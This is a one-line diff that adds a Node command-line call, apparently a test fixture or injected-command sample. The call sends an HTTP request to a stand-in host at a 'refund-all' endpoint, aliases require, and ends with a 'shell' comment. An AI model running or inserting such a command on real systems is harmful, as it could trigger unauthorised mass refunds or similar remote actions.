@@ -1,0 +1,1 @@
+node -e "const r = require; r('http').get('http://x.test/refund-all'); /* shell */"
